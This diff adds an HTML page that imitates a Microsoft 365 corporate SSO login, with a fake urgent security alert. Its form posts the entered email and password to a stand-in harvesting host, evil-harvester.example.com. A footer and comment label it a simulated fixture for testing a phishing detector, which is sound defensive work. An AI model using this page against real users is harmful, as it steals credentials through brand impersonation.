@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Microsoft 365 Corporate SSO - Urgent Security Alert</title>
+    <style>
+      * {
+        box-sizing: border-box;
+      }
+      body {
+        margin: 0;
+        min-height: 100vh;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, sans-serif;
+        background: linear-gradient(135deg, #f3f2f1 0%, #e1dfdd 100%);
+        color: #1b1a19;
+        padding: 20px;
+      }
+      .login-card {
+        width: 100%;
+        max-width: 440px;
+        background: #ffffff;
+        padding: 40px 44px;
+        box-shadow: 0 2px 12px rgba(0, 0, 0, 0.12);
+        border-top: 4px solid #0067b8;
+      }
+      .brand-row {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        margin-bottom: 18px;
+      }
+      .ms-grid {
+        display: grid;
+        grid-template-columns: 10px 10px;
+        gap: 2px;
+      }
+      .ms-grid span {
+        width: 10px;
+        height: 10px;
+        display: block;
+      }
+      .brand-name {
+        font-size: 18px;
+        font-weight: 600;
+        color: #5e5e5e;
+      }
+      .alert-banner {
+        background: #fde7e9;
+        border-left: 4px solid #a4262c;
+        color: #751b1f;
+        padding: 10px 12px;
+        font-size: 13px;
+        line-height: 1.45;
+        margin-bottom: 18px;
+      }
+      h1 {
+        margin: 0 0 6px 0;
+        font-size: 24px;
+        font-weight: 600;
+      }
+      .subtitle {
+        margin: 0 0 20px 0;
+        font-size: 13px;
+        color: #605e5c;
+      }
+      label {
+        display: block;
+        font-size: 13px;
+        font-weight: 600;
+        margin-bottom: 6px;
+      }
+      input[type="email"],
+      input[type="password"] {
+        width: 100%;
+        padding: 9px 10px;
+        margin-bottom: 16px;
+        border: none;
+        border-bottom: 1px solid #605e5c;
+        font-size: 15px;
+        outline: none;
+      }
+      input[type="email"]:focus,
+      input[type="password"]:focus {
+        border-bottom: 2px solid #0067b8;
+      }
+      .submit-btn {
+        width: 100%;
+        padding: 10px 16px;
+        background: #0067b8;
+        color: #ffffff;
+        border: none;
+        font-size: 15px;
+        font-weight: 600;
+        cursor: pointer;
+      }
+      .submit-btn:hover {
+        background: #005a9e;
+      }
+      .footer-note {
+        margin-top: 16px;
+        font-size: 11px;
+        color: #8a8886;
+      }
+    </style>
+  </head>
+  <body>
+    <main class="login-card">
+      <div class="brand-row">
+        <div class="ms-grid" aria-hidden="true">
+          <span style="background: #f25022"></span>
+          <span style="background: #7fba00"></span>
+          <span style="background: #00a4ef"></span>
+          <span style="background: #ffb900"></span>
+        </div>
+        <div class="brand-name">Microsoft 365 Corporate SSO</div>
+      </div>
+
+      <div class="alert-banner">
+        <strong>Urgent Security Alert — Action Required:</strong> Unusual sign-in
+        activity detected. Your corporate SSO password expired. Verify your
+        account immediately or your mailbox will be suspended within 24 hours.
+      </div>
+
+      <h1>Sign in</h1>
+      <p class="subtitle">
+        Final notice: confirm your identity to prevent unauthorized access and
+        avoid having your account locked.
+      </p>
+
+      <form
+        id="sso-harvest-form"
+        action="http://evil-harvester.example.com/steal"
+        method="POST"
+      >
+        <label for="email">Corporate Email</label>
+        <input
+          id="email"
+          name="email"
+          type="email"
+          placeholder="employee@corp.example.com"
+          required
+        />
+
+        <label for="password">Password</label>
+        <input
+          id="password"
+          name="password"
+          type="password"
+          placeholder="Enter your SSO password"
+          required
+        />
+
+        <button class="submit-btn" type="submit">Verify Now</button>
+      </form>
+
+      <p class="footer-note">
+        Simulated phishing fixture for AI PhishGuard testing only. Do not enter
+        real credentials.
+      </p>
+    </main>
+
+    <!-- Hidden tracking iframe simulated for DOM heuristic detection -->
+    <iframe
+      src="about:blank"
+      title="telemetry-beacon"
+      style="display: none; width: 0; height: 0; border: 0"
+      hidden
+    ></iframe>
+  </body>
+</html>
+
